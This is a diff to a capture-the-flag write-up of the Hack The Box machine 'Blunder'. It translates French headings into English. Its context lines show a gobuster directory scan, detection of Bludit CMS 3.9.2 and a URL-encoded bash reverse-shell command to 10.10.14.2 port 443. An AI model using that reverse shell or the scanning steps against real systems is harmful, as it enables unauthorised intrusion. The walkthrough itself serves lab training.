@@ -110,13 +110,13 @@ gobuster dir -u http://blunder.htb/ -w /usr/share/SecLists/Discovery/Web-Content
 
 <figure><img src="../../../.gitbook/assets/image (1080).png" alt=""><figcaption></figcaption></figure>
 
-**Identification du CMS**
+**CMS Identification**
 
 By accessing **/admin**, the Bludit CMS (version **3.9.2**) is detected.
 
 <figure><img src="../../../.gitbook/assets/image (2460).png" alt="" width="360"><figcaption></figcaption></figure>
 
-## **Exploitation de Bludit CMS**
+## **Bludit CMS Exploitation**
 
 <figure><img src="../../../.gitbook/assets/image (2459).png" alt=""><figcaption></figcaption></figure>
 
@@ -347,7 +347,7 @@ bash -c "bash -i >%26 /dev/tcp/10.10.14.2/443 0>%261"
 
 <figure><img src="../../../.gitbook/assets/image (1096).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Gestion de la session terminal** :
+**Terminal Session Management** :
 
 ```bash
 script /dev/null -c bash
